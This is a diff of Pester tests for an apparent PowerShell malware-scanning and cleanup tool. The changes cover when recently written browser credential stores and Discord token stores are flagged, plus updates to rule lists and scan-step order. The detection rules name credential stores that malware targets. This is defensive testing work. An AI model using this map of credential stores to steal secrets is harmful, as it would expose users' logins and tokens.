+        $script:Findings[0].Removable | Should -BeFalse
+        $script:InfectionStart = $null
     }
 }
 
@@ -2519,12 +2969,17 @@ Describe 'Browser artifacts and credential stores' {
         Set-Content -LiteralPath $db -Value 'sqlite'
         (Get-Item -LiteralPath $db).LastWriteTime = (Get-Date)
 
+        # Normal use writes here all day, so on a clean PC it is no news.
+        Test-BrowserArtifacts -LocalAppData $local -AppData $roam -Now (Get-Date)
+        $script:Findings.Count | Should -Be 0
+
+        Add-Finding -Rule 'X' -Severity High -Category File -Title 'malware' -Target 'C:\bad.exe'
         Test-BrowserArtifacts -LocalAppData $local -AppData $roam -Now (Get-Date)
 
-        $script:Findings.Count | Should -Be 1
-        $script:Findings[0].Rule | Should -Be 'BROWSER-CREDENTIALS'
-        $script:Findings[0].Severity | Should -Be 'Low'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings.Count | Should -Be 2
+        $script:Findings[1].Rule | Should -Be 'BROWSER-CREDENTIALS'
+        $script:Findings[1].Severity | Should -Be 'Low'
+        $script:Findings[1].Removable | Should -BeFalse
     }
 
     It 'ignores an old browser credential file' {
@@ -2550,11 +3005,16 @@ Describe 'Browser artifacts and credential stores' {
         Set-Content -LiteralPath $file -Value 'data'
         (Get-Item -LiteralPath $file).LastWriteTime = (Get-Date)
 
+        # Normal use writes here all day, so on a clean PC it is no news.
+        Test-BrowserArtifacts -LocalAppData $local -AppData $roam -Now (Get-Date)
+        $script:Findings.Count | Should -Be 0
+
+        Add-Finding -Rule 'X' -Severity High -Category File -Title 'malware' -Target 'C:\bad.exe'
         Test-BrowserArtifacts -LocalAppData $local -AppData $roam -Now (Get-Date)
 
-        $script:Findings.Count | Should -Be 1
-        $script:Findings[0].Rule | Should -Be 'DISCORD-TOKEN-STORE'
-        $script:Findings[0].Severity | Should -Be 'Low'
+        $script:Findings.Count | Should -Be 2
+        $script:Findings[1].Rule | Should -Be 'DISCORD-TOKEN-STORE'
+        $script:Findings[1].Severity | Should -Be 'Low'
     }
 }
 
@@ -3405,7 +3865,7 @@ Describe 'Removal and repair' {
 
     It 'has a decision for every rule in the engine' {
         # Evidence and status. Everything else must be resolvable.
-        $evidence = @('DISCORD-MOD', 'HOSTS-BLOCK', 'PREFETCH', 'BAM', 'DEFENDER-UNKNOWN', 'BROWSER-CREDENTIALS', 'DISCORD-TOKEN-STORE', 'PSSCRIPTBLOCK', 'DEFENDER-HISTORY')
+        $evidence = @('DISCORD-MOD', 'HOSTS-BLOCK', 'PREFETCH', 'BAM', 'DEFENDER-UNKNOWN', 'BROWSER-CREDENTIALS', 'DISCORD-TOKEN-STORE', 'PSSCRIPTBLOCK', 'DEFENDER-HISTORY', 'ORIGIN-GAME')
         $text = $content -replace '`\r?\n\s*', ' '
         $rules = @([regex]::Matches($text, "Add-Finding -Rule '([A-Z0-9-]+)'([^\r\n]*)") | ForEach-Object {
             if ($_.Groups[2].Value -notmatch '-Removable') { $_.Groups[1].Value }
@@ -3929,7 +4389,8 @@ Describe 'Cleanup verification' {
     }
 
     It 'includes the new removal checks in the verification pass' {
-        $script:VerificationChecks.Count | Should -Be 27
+        $script:VerificationChecks.Count | Should -Be 28
+        $script:VerificationChecks | Should -Contain 'Test-AfterTheft'
         $script:VerificationChecks | Should -Contain 'Test-GameLoader'
         $script:VerificationChecks | Should -Contain 'Test-SecuritySettings'
         $script:VerificationChecks | Should -Contain 'Test-RunMru'
@@ -4068,10 +4529,11 @@ Describe 'The window' {
 
     It 'runs every check once and shows it under a known area' {
         $names = @($script:ScanSteps | ForEach-Object { $_[0] })
-        $names.Count | Should -Be 33
-        @($names | Sort-Object -Unique).Count | Should -Be 33
-        $names[-1] | Should -Be 'Test-DeepSweep'
-        $names[-2] | Should -Be 'Test-Origin'
+        $names.Count | Should -Be 34
+        @($names | Sort-Object -Unique).Count | Should -Be 34
+        # The question how it got in needs what the sweep finds.
+        $names[-1] | Should -Be 'Test-Origin'
+        $names[-2] | Should -Be 'Test-DeepSweep'
         $areas = @($script:AreaList | ForEach-Object { $_[0] })
         foreach ($step in $script:ScanSteps) {
             Get-Command -Name $step[0] -CommandType Function -ErrorAction SilentlyContinue | Should -Not -BeNullOrEmpty -Because "$($step[0]) must exist"
